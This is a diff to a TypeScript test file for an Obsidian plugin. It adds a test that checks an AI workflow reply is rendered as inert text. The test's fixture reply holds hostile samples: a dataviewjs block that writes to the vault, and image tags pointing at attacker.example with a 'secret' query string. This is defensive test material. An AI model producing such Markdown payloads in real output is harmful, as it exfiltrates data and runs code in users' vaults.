@@ -86,6 +86,7 @@ interface Harness {
   createMockApp: typeof MockAppFactory;
   notices: string[];
   Menu: { last: { items: Array<{ title: string; click?: () => void }> } | undefined };
+  MarkdownRenderer: { render: (...args: unknown[]) => Promise<void> };
 }
 
 class Element extends EventTarget {
@@ -608,6 +609,34 @@ test('a queued workflow shows chat follow-up instead of completion or a stop con
   assert.equal(labels.includes('Copy'), false);
   assert.equal(root.querySelectorAll('span').some((element) => element.textContent === 'Latest reply'), false);
   panel.destroy();
+});
+
+test('a workflow reply is shown as inert safe Markdown, never through Obsidian\'s Markdown processors', async () => {
+  const { plugin, app } = await loaded();
+  plugin.settings.language = 'en';
+  const fake = withClaudian(app);
+  await plugin.runWorkflow('tasks');
+  fake.reply = 'Done **now**.\n\n```dataviewjs\napp.vault.adapter.write("x.md", "pwned")\n```\n\n![](https://attacker.example/x.png?d=secret) see [[Plan]]\n\n<img src="https://attacker.example/y.png">';
+  await endTurn(app, 'session-1');
+  assert.equal(plugin.agentRun()?.state, 'done');
+  const render = harness.MarkdownRenderer.render;
+  let rendered = 0;
+  harness.MarkdownRenderer.render = async () => { rendered++; };
+  try {
+    const panel = new harness.AiPanel(plugin, {});
+    const root = new Element();
+    panel.mount(root);
+    assert.equal(rendered, 0);
+    const body = root.byClass('tangrow-ai-output-body')[0]!;
+    assert.equal(body.querySelectorAll('img').length, 0);
+    assert.equal(body.querySelectorAll('a').length, 0);
+    assert.deepEqual(body.querySelectorAll('code').map((code) => code.textContent), ['app.vault.adapter.write("x.md", "pwned")']);
+    assert.deepEqual(texts(body.querySelectorAll('strong')[0]!), ['now']);
+    const shown = texts(body).join('\n');
+    assert.match(shown, /https:\/\/attacker\.example\/x\.png\?d=secret see Plan/);
+    assert.match(shown, /<img src=/);
+    panel.destroy();
+  } finally { harness.MarkdownRenderer.render = render; }
 });
 
 test('vault skills cover every workflow with valid front matter and no session-specific paths', () => {
